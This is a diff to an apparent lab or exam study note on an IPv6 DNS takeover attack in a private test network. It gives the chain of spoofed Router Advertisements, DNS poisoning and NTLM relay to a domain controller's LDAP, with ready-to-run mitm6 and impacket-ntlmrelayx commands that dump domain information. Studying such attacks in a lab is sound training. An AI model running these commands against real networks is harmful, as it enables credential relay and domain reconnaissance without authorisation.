@@ -5,13 +5,14 @@
 - **Victim Client (Windows 10):** `192.168.10.2`
 - **Attacker (Kali Linux):** `192.168.10.3`
 
-**Exam Key Points:** Exploits Windows' default **IPv6 prioritization** over IPv4 via **SLAAC** (auto-config via Router Advertisements). Chain: Spoof RAs > Hijack IPv6 DNS > Victim sets attacker as default DNS > DNS poisoning > Redirect HTTP traffic & relay NTLM auth to DC LDAP (`ntlmrelayx`) to dump domain info.
+**Exam Key Points:** Exploits Windows' default **IPv6 prioritization** over IPv4 via **SLAAC** (auto-config via Router Advertisements). 
+Chain: Spoof RAs > Hijack IPv6 DNS > Victim sets attacker as default DNS > DNS poisoning > Redirect HTTP traffic & relay NTLM auth to DC LDAP (`ntlmrelayx`) to dump domain info.
 
 ## 1. Start mitm6 (Kali — Tab 1 as Root)
-`sudo mitm6 -i eth0 -d surya.com`
+`sudo mitm6 -i eth0 -d name.com`
 
 ## 2. Start NTLMRelayx to LDAP (Kali — Tab 2)
-`sudo impacket-ntlmrelayx -t ldap://192.168.10.1 -wh surya.com --no-da --no-acl -l loot0`
+`sudo impacket-ntlmrelayx -t ldap://192.168.10.1 -wh name.com --no-da --no-acl -l loot0`
 
 ## 3. Check Kali IPv6 Address (Kali — Tab 3)
 `ip a` > Note `eth0` link-local `inet6` address (e.g., `fe80::.../64`)
